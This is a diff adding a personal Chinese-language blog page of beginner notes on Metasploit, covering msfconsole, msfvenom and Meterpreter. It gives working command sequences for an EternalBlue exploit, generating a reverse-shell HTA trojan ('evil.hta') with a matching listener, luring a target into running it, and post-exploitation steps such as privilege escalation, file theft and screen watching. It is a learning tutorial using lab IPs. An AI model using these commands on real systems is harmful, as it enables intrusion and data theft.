@@ -1,0 +1,895 @@
+<!doctype html>
+<html
+  lang="zh-cn" 
+  data-theme-mode="auto"
+  >
+  <head><meta charset="utf-8" />
+<meta
+  name="viewport"
+  content="width=device-width, initial-scale=1, shrink-to-fit=no"
+/><title>
+  Metasploit 入门：模块术语与攻击流程 | Houchenhao
+</title>
+<meta name="description" content="我是网络安全小登，欢迎大家来到我的博客"/><script>
+  window.siteConfig = JSON.parse("{\"anchor_icon\":null,\"base\":\"https://Houchenhao.github.io/\",\"clipboard\":{\"copyright\":{\"count\":50,\"enable\":false,\"license_type\":\"by-nc-sa\"},\"fail\":{\"en\":\"Copy failed (ﾟ⊿ﾟ)ﾂ\",\"ja\":\"コピー失敗 (ﾟ⊿ﾟ)ﾂ\",\"pt-br\":\"Falha ao copiar (ﾟ⊿ﾟ)ﾂ\",\"zh-cn\":\"复制失败 (ﾟ⊿ﾟ)ﾂ\",\"zh-tw\":\"複製失敗 (ﾟ⊿ﾟ)ﾂ\"},\"success\":{\"en\":\"Copy successfully (*^▽^*)\",\"ja\":\"コピー成功 (*^▽^*)\",\"pt-br\":\"Copiado com sucesso (*^▽^*)\",\"zh-cn\":\"复制成功 (*^▽^*)\",\"zh-tw\":\"複製成功 (*^▽^*)\"}},\"code_block\":{\"expand\":true},\"icon_font\":\"4552607_a0oqhord1y\",\"outdate\":{\"daysago\":180,\"enable\":false,\"message\":{\"en\":\"This article was last updated on {time}. Please note that the content may no longer be applicable.\",\"ja\":\"この記事は最終更新日：{time}。記載内容が現在有効でない可能性がありますのでご注意ください。\",\"pt-br\":\"Este artigo foi atualizado pela última vez em {time}. Observe que o conteúdo pode não ser mais aplicável.\",\"zh-cn\":\"本文最后更新于 {time}，请注意文中内容可能已不适用。\",\"zh-tw\":\"本文最後更新於 {time}，請注意文中內容可能已不適用。\"}}}");
+  
+</script>
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link
+  rel="preload"
+  as="style"
+  href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic%7cNoto%20Serif%20SC:400,400italic,700,700italic&amp;display=swap"
+/>
+<link
+  rel="stylesheet"
+  href="https://fonts.googleapis.com/css?family=Mulish:400,400italic,700,700italic%7cNoto%20Serif%20SC:400,400italic,700,700italic&amp;display=swap"
+  media="print"
+  onload="this.media='all'"
+/>
+<link
+    rel="preload"
+    href="//at.alicdn.com/t/c/font_4552607_a0oqhord1y.woff2"
+    as="font"
+    type="font/woff2"
+    crossorigin="anonymous"
+  /><link rel="stylesheet" href="/css/loader.min.ac746e154f756f8220326eeb52a719f142ab038be5a8ddf30ea5ef15ef2356ea.css" /><meta property="og:type" content="website" />
+  <meta property="og:title" content="Metasploit 入门：模块术语与攻击流程 | Houchenhao" />
+  <meta
+    property="og:description"
+    content="我是网络安全小登，欢迎大家来到我的博客"
+  />
+  <meta property="og:url" content="https://Houchenhao.github.io/post/metasploit%E5%85%A5%E9%97%A8/" />
+  <meta
+    property="og:site_name"
+    content="我的个人博客"
+  />
+  <meta property="og:image" content="https://Houchenhao.github.io/images/banner.jpg" />
+  <meta property="article:author" content="Houchenhao" />
+  <meta property="article:published_time" content="2026-04-22T08:55:00&#43;08:00" />
+  <meta property="article:modified_time" content="2026-04-22T08:55:00&#43;08:00" /><meta property="article:tag" content="Metasploit, msfconsole, msfvenom" /><meta name="twitter:card" content="summary" /><meta name="twitter:image" content="https://Houchenhao.github.io/images/banner.jpg" />
+<link rel="shortcut icon" href="/favicon.ico"><link rel="stylesheet" href="/css/main.min.97aa948a2dd370a40a0c52ce12da2f6f76a5ad8cf1e9e074c17bc7fa689e07eb.css" /><link
+    rel="preload"
+    as="style"
+    href="https://npm.webcache.cn/photoswipe@5.4.4/dist/photoswipe.css"
+    integrity="sha384-IfxC36XL/toUyJ939C73PcgMuRzAZuIzZxE38drsmO5p6jD7ei&#43;Zx/1oA/0l8ysE" crossorigin="anonymous"
+    onload="this.onload=null;this.rel='stylesheet'"
+  /><link
+    rel="preload"
+    as="style"
+    href="https://npm.webcache.cn/katex@0.16.24/dist/katex.min.css"
+    integrity="sha384-tTgKLjMYmJr94v8qu2PE5MUGSMbyN2xiH266JUB3gpm8vnnJywd1dWSOEfrFz&#43;YI" crossorigin="anonymous"
+    onload="this.onload=null;this.rel='stylesheet'"
+  /><script
+    src="https://npm.webcache.cn/pace-js@1.2.4/pace.min.js"
+    
+    
+    
+    
+    integrity="sha384-k6YtvFUEIuEFBdrLKJ3YAUbBki333tj1CSUisai5Cswsg9wcLNaPzsTHDswp4Az8" crossorigin="anonymous"></script><link
+    rel="stylesheet"
+    href="https://npm.webcache.cn/@reimujs/aos@0.1.2/dist/aos.css"
+    integrity="sha384-GMRP93c6Hkz9JVKGAuRR3nTS7M07RwPgTFenXiosjq2VbVgvdDNcz1g6Mkj8AONa" crossorigin="anonymous"/></head>
+  <body><div id='loader'>
+    <div class="loading-left-bg loading-bg"></div>
+    <div class="loading-right-bg loading-bg"></div>
+    <div class="spinner-box">
+      <div class="loading-taichi rotate"><svg width="150" height="150" viewBox="0 0 1024 1024" class="icon" version="1.1" xmlns="https://www.w3.org/2000/svg" shape-rendering="geometricPrecision">
+            <path d="M303.5 432A80 80 0 0 1 291.5 592A80 80 0 0 1 303.5 432z" fill="var(--red-1, #ff5252)" />
+            <path d="M512 65A447 447 0 0 1 512 959L512 929A417 417 0 0 0 512 95A417 417 0 0 0 512 929L512 959A447 447 0 0 1 512 65z 
+          M512 95A417 417 0 0 1 929 512A208.5 208.5 0 0 1 720.5 720.5L720.5 592A80 80 0 0 0 720.5 432A80 80 0 0 0 720.5 592L720.5 720.5A208.5 208.5 0 0 1 512 512A208.5 208.5 0 0 0 303.5 303.5A208.5 208.5 0 0 0 95 512A417 417 0 0 1 512 95z" fill="var(--red-1, #ff5252)" />
+          </svg></div><div class="loading-word">加载中...</div>
+    </div>
+  </div>
+  </div>
+  <script>
+    var time = null;
+    var loaderEl = document.getElementById('loader');
+    var startLoading = () => {
+      time = Date.now();
+      loaderEl.classList.remove("loading");
+    }
+    var hideLoader = () => {
+      document.body.style.overflow = 'auto';
+      loader.classList.add('loading');
+    };
+
+    var endLoading = () => {
+      if (!time) {
+        hideLoader();
+      } else {
+        if (Date.now() - time > 500) {
+          time = null;
+          hideLoader();
+        } else {
+          setTimeout(endLoading, 500 - (Date.now() - time));
+          time = null;
+        }
+      }
+    }
+    window.addEventListener('DOMContentLoaded', endLoading);
+    loaderEl.addEventListener('click', endLoading);
+  </script><div id="copy-tooltip"></div>
+<div id="lang-tooltip">
+本文章没有找到对应的语言版本
+</div>
+<div id="heatmap-tooltip"></div><div id="container">
+      <div id="wrap"><div id="header-nav">
+  <nav id="main-nav" aria-label="Primary navigation"><a class="main-nav-link-wrap" href="/"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="home icon" class="" style="height: 1em;"></div><span class="main-nav-link">首页</span>
+      </a><a class="main-nav-link-wrap" href="/archives"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="archives icon" class="" style="height: 1em;"></div><span class="main-nav-link">归档</span>
+      </a><a class="main-nav-link-wrap" href="/about"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="about icon" class="" style="height: 1em;"></div><span class="main-nav-link">关于</span>
+      </a><a class="main-nav-link-wrap" href="/friend"><div class='main-nav-icon icon '><img src="/images/mama.png" alt="friend icon" class="" style="height: 1em;"></div><span class="main-nav-link">友链</span>
+      </a><a id="main-nav-toggle" class="nav-icon" aria-label="Toggle navigation" role="button"></a>
+  </nav>
+  <nav id="sub-nav" aria-label="Secondary navigation"></nav></div>
+<header id="header" aria-label="Site header"><picture></picture><img  fetchpriority="high" src="/images/banner.jpg" alt="Metasploit 入门：模块术语与攻击流程"><div id="header-outer">
+    <div id="header-title"><span id="logo">
+            <h1 data-aos="slide-up">Metasploit 入门：模块术语与攻击流程</h1>
+          </span><h2 id="subtitle-wrap" data-aos="slide-down"></h2></div>
+  </div>
+</header><div id="content"
+          aria-label="Page content"
+          
+          class="sidebar-right"  ><aside id="sidebar" aria-label="Sidebar"><div class="sidebar-wrapper-container sticky"><div class="sidebar-wrapper">
+    <div
+      class="sidebar-wrap"
+      data-aos="fade-up"
+    ><div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class">
+  <nav id="TableOfContents">
+  <ul>
+    <li>
+      <ul>
+        <li></li>
+        <li><a href="#-msfconsole主控台">📡 msfconsole：主控台</a></li>
+        <li><a href="#-msfvenom载荷生成器">🧬 msfvenom：载荷生成器</a></li>
+        <li><a href="#-主动攻击与被动攻击的一般流程">⚔️ 主动攻击与被动攻击的一般流程</a></li>
+      </ul>
+    </li>
+  </ul>
+</nav>
+</div></div>
+          <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img
+    data-src="/avatar/avatar.jpg"
+    data-sizes="auto"
+    alt="Houchenhao"
+    class="lazyload"
+  />
+  <div class="sidebar-author-name">Houchenhao</div>
+  <div class="sidebar-description">我是网络安全小登，欢迎大家来到我的博客</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div><div class="sidebar-state-number">19</div>
+  </div>
+  <a class="sidebar-state-category" href="/categories/" aria-label="sidebar-state-category-link">
+    <div>分类</div>
+    <div class="sidebar-state-number">
+      8
+    </div>
+  </a>
+  <a class="sidebar-state-tag" href="/tags/" aria-label="sidebar-state-tag-link">
+    <div>标签</div>
+    <div class="sidebar-state-number">57</div>
+  </a>
+</div>
+<div class="sidebar-social" ><div class="icon-email sidebar-social-icon">
+        <a
+          href="mailto:3405944767@qq.com"
+          itemprop="url"
+          target="_blank"
+          aria-label="email"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div><div class="icon-github sidebar-social-icon">
+        <a
+          href="https://github.com/Houchenhao"
+          itemprop="url"
+          target="_blank"
+          aria-label="github"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div></div><div class="sidebar-menu"><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/"
+        aria-label="首页"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="home icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">首页</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/archives"
+        aria-label="归档"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="archives icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">归档</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/about"
+        aria-label="关于"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="about icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">关于</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/friend"
+        aria-label="友链"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="friend icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">友链</div>
+    </div></div></div><div class="sidebar-btn-wrapper" style="position:static">
+            <div class="sidebar-toc-btn current"></div>
+            <div class="sidebar-common-btn"></div>
+          </div></div>
+  </div><div class="sidebar-widget"></div></div></aside>
+<section id="main" aria-label="Main content"><article
+  class="h-entry article"
+  itemscope
+  itemtype="https://schema.org/BlogPosting"
+>
+  <div
+    class="article-inner"
+    data-aos="fade-up"
+  >
+    <div class="article-meta"><div class="article-date">
+  <span
+    class="article-date-link icon-calendar"
+    data-aos="zoom-in"
+  >
+    <time datetime="2026-04-22 08:55:00 &#43;0800 CST" itemprop="datePublished"
+      >2026-04-22</time
+    >
+    <time style="display: none;" id="post-update-time"
+      >2026-04-22</time
+    >
+  </span></div>
+</div><div class="hr-line"></div><div class="e-content article-entry" itemprop="articleBody"><h1 id="metasploit">
+<a class="header-anchor" href="#metasploit"></a>
+Metasploit
+</h1><p>一个漏洞框架，简称<strong>MSF</strong></p>
+<p>漏洞利用，后端渗透</p>
+<h4 id="专业术语">
+<a class="header-anchor" href="#%e4%b8%93%e4%b8%9a%e6%9c%af%e8%af%ad"></a>
+专业术语：
+</h4><p>exploit   exp武器</p>
+<p>payload 攻击载荷</p>
+<p>shellcode 拿权限，利用软件漏洞   本地和远程</p>
+<p>module 漏洞攻击辅助</p>
+<p>lisener 监听器</p>
+<p><img src="/images/image-20260406113628398.png" alt="image-20260406113628398"></p>
+<p>service postgresql start</p>
+<p>msfdb init</p>
+<p>msfconsole</p>
+<p>db_status</p>
+<p><strong>msfconsole的：</strong></p>
+<p>show wxploits   查看所有可用的渗透攻击程序代码</p>
+<p>show auxiliary  查看所有可用的辅助攻击工具</p>
+<p>show options  查看该模块所有可用选项</p>
+<p>show payloads 查看该模块适用的所有载荷代码</p>
+<p>show targets  查看该模块适用的攻击目标类型</p>
+<p>info</p>
+<p><strong>msfvenom的:</strong></p>
+<p>-p payload</p>
+<p>-e 编码方式</p>
+<p>-i 编码次数</p>
+<p>-b  在生成的程序中避免出现的值</p>
+<p>LOHOST,LPORT 监听上线的主机IP和端口</p>
+<p>-f exe 生成EXE格式</p>
+<p><img src="/images/image-20260406120806711.png" alt="image-20260406120806711"></p>
+<p><img src="/images/image-20260406120936955.png" alt="image-20260406120936955"></p>
+<p>MSF：</p>
+<p><code>msfconsole</code>和<code>msfvenom</code>是Metasploit框架中的两个核心组件，一个用于交互式攻击指挥，另一个用于生成恶意载荷。</p>
+<p>具体区别如下：</p>
+<h3 id="-msfconsole主控台">
+<a class="header-anchor" href="#-msfconsole%e4%b8%bb%e6%8e%a7%e5%8f%b0"></a>
+📡 msfconsole：主控台
+</h3><p><code>msfconsole</code>是Metasploit框架最主要的<strong>命令行接口</strong>。你可以把它理解为整个渗透测试操作的中心控制平台。</p>
+<ul>
+<li><strong>核心功能</strong>：在这里输入各种命令来启动攻击模块（Exploit）、管理攻击载荷（Payload）、建立监听器、以及控制已经攻陷的目标主机（通过Meterpreter会话）。</li>
+<li><strong>工作方式</strong>：提供一个交互式环境，让你能够搜索并使用Metasploit框架内数以千计的模块（如漏洞利用、扫描器等），并对这些模块进行详细的参数配置。</li>
+</ul>
+<h3 id="-msfvenom载荷生成器">
+<a class="header-anchor" href="#-msfvenom%e8%bd%bd%e8%8d%b7%e7%94%9f%e6%88%90%e5%99%a8"></a>
+🧬 msfvenom：载荷生成器
+</h3><p><code>msfvenom</code>是一个<strong>独立的命令行工具</strong>，专门用于生成和编码攻击载荷。它由旧版工具<code>msfpayload</code>和<code>msfencode</code>合并而来。</p>
+<ul>
+<li><strong>核心功能</strong>：根据你的要求，“定制”生成一个恶意程序或一段代码（即Payload）。</li>
+<li><strong>工作方式</strong>：你通过参数指定Payload的类型（如<code>windows/meterpreter/reverse_tcp</code>）、你的IP地址（<code>LHOST</code>）、监听端口（<code>LPORT</code>）以及输出格式（如<code>exe</code>、<code>elf</code>、<code>python</code>等），它会生成对应的恶意文件。</li>
+</ul>
+<blockquote>
+<p><strong>一句话总结</strong>：<strong><code>msfvenom</code>负责制造“炮弹”（生成木马），而<code>msfconsole</code>负责发射“炮弹”并接收“战果”（配置监听器并控制目标）。</strong></p>
+</blockquote>
+<hr>
+<h3 id="-主动攻击与被动攻击的一般流程">
+<a class="header-anchor" href="#-%e4%b8%bb%e5%8a%a8%e6%94%bb%e5%87%bb%e4%b8%8e%e8%a2%ab%e5%8a%a8%e6%94%bb%e5%87%bb%e7%9a%84%e4%b8%80%e8%88%ac%e6%b5%81%e7%a8%8b"></a>
+⚔️ 主动攻击与被动攻击的一般流程
+</h3><p>在MSF中，攻击模式主要分为**主动（Active）<strong>和</strong>被动（Passive）**两种。</p>
+<h4 id="1-主动攻击流程">
+<a class="header-anchor" href="#1-%e4%b8%bb%e5%8a%a8%e6%94%bb%e5%87%bb%e6%b5%81%e7%a8%8b"></a>
+1. 主动攻击流程
+</h4><p>主动攻击是指攻击机<strong>主动向目标机的开放端口发送攻击数据</strong>。这类攻击通常利用目标系统上运行的网络服务漏洞（如SMB、RPC等）。</p>
+<p><strong>特点</strong>：直接、快速，但容易被防火墙拦截或触发入侵检测系统（IDS）警报。</p>
+<p><strong>一般流程</strong>：</p>
+<ol>
+<li>
+<p><strong>信息收集</strong>：使用Nmap等工具扫描目标，发现其开放端口和操作系统版本。</p>
+</li>
+<li>
+<p><strong>启动控制台</strong>：在Kali Linux中输入<code>msfconsole</code>启动主控台。</p>
+</li>
+<li>
+<p><strong>搜索模块</strong>：根据漏洞信息搜索对应的攻击模块，例如著名的<code>ms17_010_eternalblue</code>（永恒之蓝）。</p>
+<p>bash</p>
+<pre tabindex="0"><code>search ms17-010
+</code></pre></li>
+<li>
+<p><strong>使用模块</strong>：选定要使用的攻击模块。</p>
+<p>bash</p>
+<pre tabindex="0"><code>use exploit/windows/smb/ms17_010_eternalblue
+</code></pre></li>
+<li>
+<p><strong>配置参数</strong>：使用<code>show options</code>查看必填项，通常需要设置目标IP（<code>RHOSTS</code>）和本机IP（<code>LHOST</code>，用于反向连接时）。</p>
+<p>bash</p>
+<pre tabindex="0"><code>set RHOSTS 192.168.1.100
+set LHOST 192.168.1.5
+</code></pre></li>
+<li>
+<p><strong>选择载荷</strong>：设定攻击成功后回连的载荷（Payload），通常选用反向连接的Meterpreter。</p>
+<p>bash</p>
+<pre tabindex="0"><code>set PAYLOAD windows/x64/meterpreter/reverse_tcp
+</code></pre></li>
+<li>
+<p><strong>发动攻击</strong>：输入<code>run</code>或<code>exploit</code>执行攻击。</p>
+<p>bash</p>
+<pre tabindex="0"><code>exploit
+</code></pre></li>
+<li>
+<p><strong>后渗透</strong>：攻击如果成功，会建立一个Meterpreter会话，输入<code>sessions -i 1</code>进入会话进行后续操作。</p>
+</li>
+</ol>
+<h4 id="2-被动攻击流程">
+<a class="header-anchor" href="#2-%e8%a2%ab%e5%8a%a8%e6%94%bb%e5%87%bb%e6%b5%81%e7%a8%8b"></a>
+2. 被动攻击流程
+</h4><p>被动攻击是指攻击机<strong>在本地搭建一个恶意的服务器（如Web、FTP服务器）</strong>，诱导目标客户端（如浏览器、Office软件）主动连接过来，从而触发漏洞。</p>
+<p><strong>特点</strong>：需要一定的社会工程学技巧来欺骗用户，但成功率更高，且能穿透大部分边界防火墙。</p>
+<p><strong>一般流程</strong>：</p>
+<ol>
+<li>
+<p><strong>生成木马</strong>：使用<code>msfvenom</code>生成一个恶意文件，例如一个包含恶意宏的Word文档或一个伪装成PDF的恶意程序。</p>
+<p>bash</p>
+<pre tabindex="0"><code># 示例：生成一个HTA文件
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.5 LPORT=4444 -f hta-psh -o evil.hta
+</code></pre></li>
+<li>
+<p><strong>启动控制台</strong>：启动<code>msfconsole</code>。</p>
+</li>
+<li>
+<p><strong>配置监听</strong>：使用<code>exploit/multi/handler</code>模块，设置一个与生成木马时<strong>完全相同</strong>的Payload和IP/端口参数。</p>
+<p>bash</p>
+<pre tabindex="0"><code>use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST 192.168.1.5
+set LPORT 4444
+exploit
+</code></pre></li>
+<li>
+<p><strong>发起诱导</strong>：此时MSF会开始监听等待连接。你需要将生成的木马文件发送给目标，并想方设法诱骗他在他的电脑上运行。</p>
+</li>
+<li>
+<p><strong>获得会话</strong>：一旦目标运行了木马，MSF的监听器就会捕捉到连接，并自动建立Meterpreter会话。</p>
+</li>
+</ol>
+<p>background存会话</p>
+<p>session -1</p>
+<p>session 1进入会话   然后help直接操作就行</p>
+<p>很有可能木马会被删除</p>
+<p>所以先ps查看进程  然后migrate 3333   迁移到另外一个端口</p>
+<p>getlwd 查看当前进程</p>
+<p>getwd 查看对方进程</p>
+<p>切换目录 然后ls  可以对文件执行操作</p>
+<p>shell 进入命令行</p>
+<p>download text.txt 目录   可以下载到指定路径</p>
+<p>getuid  查看当前用户情况</p>
+<p>先getsystem  提升系统权限之后再getuid查看</p>
+<p>之后用upload 加拖拽文件 加路径 可以上传指定文件到对应靶机的路径下</p>
+<p>execute -h</p>
+<p>screenshot截图</p>
+<p>run vnc实时查看对面电脑正在进行什么操作</p>
+<p>再拿到会话后 输入help也可以进行别的操作</p>
+<p>最后可以执行几遍back退出</p>
+<p>session -l</p>
+<p>show options后   L开头是我的  R开头是对面的</p>
+<p>主动攻击还需要show target</p>
+<p><img src="/images/image-20260406212601225.png" alt="image-20260406212601225"></p>
+<p><img src="/images/image-20260406212855025.png" alt="image-20260406212855025"></p>
+</div>
+    <footer class="article-footer"><div class="share-wrapper"></div><ul class="article-category-list"><li class="article-tag-list-item" data-aos="zoom-in">
+    <a
+      class="article-category-link"
+      href="/categories/%e5%b7%a5%e5%85%b7%e5%ae%9e%e6%88%98"
+      data-aos="zoom-in"
+      >工具实战</a
+    >
+    </li></ul>
+<ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/metasploit"
+        rel="tag"
+        >Metasploit</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/msfconsole"
+        rel="tag"
+        >msfconsole</a
+      >
+    </li><li class="article-tag-list-item" data-aos="zoom-in">
+      <a
+        class="article-tag-list-link"
+        href="/tags/msfvenom"
+        rel="tag"
+        >msfvenom</a
+      >
+    </li></ul>
+</footer>
+  </div><nav
+    id="article-nav"
+    aria-label="Article navigation"
+    data-aos="fade-up"
+  ><div class="article-nav-link-wrap left"><img
+              data-src="/images/cover1.jpg"
+              data-sizes="auto"
+              alt="Windows 常用网络命令"
+              class="lazyload"
+            /><a
+          href="/post/windows%E7%BD%91%E7%BB%9C%E5%91%BD%E4%BB%A4/"
+          aria-label="前一篇:Windows 常用网络命令"
+          title="前一篇:Windows 常用网络命令"
+        ></a>
+        <div class="article-nav-caption">前一篇</div>
+        <h3 class="article-nav-title">Windows 常用网络命令</h3>
+      </div><div class="article-nav-link-wrap right"><img
+              data-src="/images/cover6.png"
+              data-sizes="auto"
+              alt="信息收集与漏洞扫描（nmap / masscan / Dirsearch）"
+              class="lazyload"
+            /><a
+          href="/post/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86%E4%B8%8E%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/"
+          aria-label="后一篇:信息收集与漏洞扫描（nmap / masscan / Dirsearch）"
+          title="后一篇:信息收集与漏洞扫描（nmap / masscan / Dirsearch）"
+        ></a>
+        <div class="article-nav-caption">后一篇</div>
+        <h3 class="article-nav-title">信息收集与漏洞扫描（nmap / masscan / Dirsearch）</h3>
+      </div></nav></article><section id="comments" data-aos="fade-up">
+<div class="comment-header"><h2 class="comment-title">说些什么吧！</h2>
+  <div class="comment-selector">
+    <div class="comment-selector-wrap"><div class="selector-item" data-selector="giscus">
+          <span>giscus</span>
+        </div></div>
+  </div>
+</div>
+
+<div class="comment-content"><div class="comment giscus-comment" data-aos="fade-up"
+     >
+    </div></div>
+</section></section>
+        </div><footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
+  <div id="footer-info"><div>
+      <span class="icon-copyright"></span>2026<span class="footer-info-sep rotate"></span>Houchenhao
+    </div><div>
+        基于&nbsp;<a
+          href="https://gohugo.io/"
+          target="_blank"
+          rel="noopener nofollow noreferrer"
+          >Hugo</a
+        >&nbsp;Theme.<a
+          href="https://github.com/D-Sketon/hugo-theme-reimu"
+          target="_blank"
+          rel="noopener nofollow noreferrer"
+          >Reimu</a
+        >
+      </div><div>
+        <span class="icon-brush"
+          >&nbsp;4.6k</span
+        >
+        &nbsp;|&nbsp;
+        <span class="icon-coffee">&nbsp;00:31</span>
+      </div><div>
+        <span class="icon-eye"></span>
+        <span id="busuanzi_container_site_pv"
+          >总访问量&nbsp;<span
+            id="busuanzi_value_site_pv"
+          ></span
+        ></span>
+        &nbsp;|&nbsp;
+        <span class="icon-user"></span>
+        <span id="busuanzi_container_site_uv"
+          >总访客量&nbsp;<span
+            id="busuanzi_value_site_uv"
+          ></span
+        ></span>
+      </div></div>
+</footer>
+<div class="sidebar-top">
+            <div class="sidebar-top-taichi rotate"></div>
+            <div class="arrow-up"></div>
+          </div><div id="mask" class="hide"></div>
+      </div><nav id="mobile-nav" aria-label="Mobile navigation">
+  <div class="sidebar-wrap"><div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class">
+  <nav id="TableOfContents">
+  <ul>
+    <li>
+      <ul>
+        <li></li>
+        <li><a href="#-msfconsole主控台">📡 msfconsole：主控台</a></li>
+        <li><a href="#-msfvenom载荷生成器">🧬 msfvenom：载荷生成器</a></li>
+        <li><a href="#-主动攻击与被动攻击的一般流程">⚔️ 主动攻击与被动攻击的一般流程</a></li>
+      </ul>
+    </li>
+  </ul>
+</nav>
+</div></div>
+        <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img
+    data-src="/avatar/avatar.jpg"
+    data-sizes="auto"
+    alt="Houchenhao"
+    class="lazyload"
+  />
+  <div class="sidebar-author-name">Houchenhao</div>
+  <div class="sidebar-description">我是网络安全小登，欢迎大家来到我的博客</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div><div class="sidebar-state-number">19</div>
+  </div>
+  <a class="sidebar-state-category" href="/categories/" aria-label="sidebar-state-category-link">
+    <div>分类</div>
+    <div class="sidebar-state-number">
+      8
+    </div>
+  </a>
+  <a class="sidebar-state-tag" href="/tags/" aria-label="sidebar-state-tag-link">
+    <div>标签</div>
+    <div class="sidebar-state-number">57</div>
+  </a>
+</div>
+<div class="sidebar-social" ><div class="icon-email sidebar-social-icon">
+        <a
+          href="mailto:3405944767@qq.com"
+          itemprop="url"
+          target="_blank"
+          aria-label="email"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div><div class="icon-github sidebar-social-icon">
+        <a
+          href="https://github.com/Houchenhao"
+          itemprop="url"
+          target="_blank"
+          aria-label="github"
+          rel="noopener nofollow noreferrer"
+        ></a>
+      </div></div><div class="sidebar-menu"><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/"
+        aria-label="首页"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="home icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">首页</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/archives"
+        aria-label="归档"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="archives icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">归档</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/about"
+        aria-label="关于"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="about icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">关于</div>
+    </div><div class="sidebar-menu-link-wrap">
+      <a
+        class="sidebar-menu-link-dummy"
+        href="/friend"
+        aria-label="友链"
+      ></a><div class='sidebar-menu-icon icon '><img src="/images/mama.png" alt="friend icon" class="" style="height: 1em;"></div><div class="sidebar-menu-link">友链</div>
+    </div></div></div></div><div class="sidebar-btn-wrapper">
+        <div class="sidebar-toc-btn current"></div>
+        <div class="sidebar-common-btn"></div>
+      </div></nav>
+</div><script
+    src="https://npm.webcache.cn/lazysizes@5.3.2/lazysizes.min.js"
+    
+    
+    
+    
+    integrity="sha384-3gT/vsepWkfz/ff7PpWNUeMzeWoH3cDhm/A8jM7ouoAK0/fP/9bcHHR5kHq2nf&#43;e" crossorigin="anonymous"></script><script
+    src="https://npm.webcache.cn/clipboard@2.0.11/dist/clipboard.min.js"
+    
+    
+    
+    
+    integrity="sha384-J08i8An/QeARD9ExYpvphB8BsyOj3Gh2TSh1aLINKO3L0cMSH2dN3E22zFoXEi0Q" crossorigin="anonymous"></script><script src="/js/main.js" integrity="" crossorigin="anonymous"  ></script><script src="/js/aos.js" integrity="" crossorigin="anonymous"  ></script><script>
+    var aosInit = () => {
+      AOS.init({
+        duration: 1000,
+        easing: "ease",
+        once: true,
+        offset: 50,
+      });
+    };
+    if (document.readyState === "loading") {
+      document.addEventListener("DOMContentLoaded", aosInit);
+    } else {
+      aosInit();
+    }
+  </script><script src="/js/pjax_main.js" integrity="" crossorigin="anonymous" data-pjax ></script><script>
+  var setupFirework = () => {
+    if (! false  || !window.matchMedia('(max-width: 768px)').matches) {
+      if (window.firework) {
+        const options = JSON.parse("{\"excludeelements\":[\"a\",\"button\"],\"particles\":[]}");
+        options.excludeElements = options.excludeelements;
+        delete options.excludeelements;
+        window.firework(options);
+      }
+    }
+  }
+</script><script
+    src="https://npm.webcache.cn/mouse-firework@0.2.0/dist/index.umd.js"
+    defer
+    
+    
+    onload="setupFirework()"
+    integrity="sha384-qi9WggRt19tv8Vc7pCHW3ulMNLwrn515zaLEWZjl1px07vz8&#43;pUoWX8n1rgq282T" crossorigin="anonymous"></script>
+
+<div id="lazy-script">
+  <div><script data-pjax>
+        window.REIMU_POST = {
+          author: "Houchenhao",
+          title: "Metasploit 入门：模块术语与攻击流程",
+          url: "https:\/\/Houchenhao.github.io\/post\/metasploit%E5%85%A5%E9%97%A8\/",
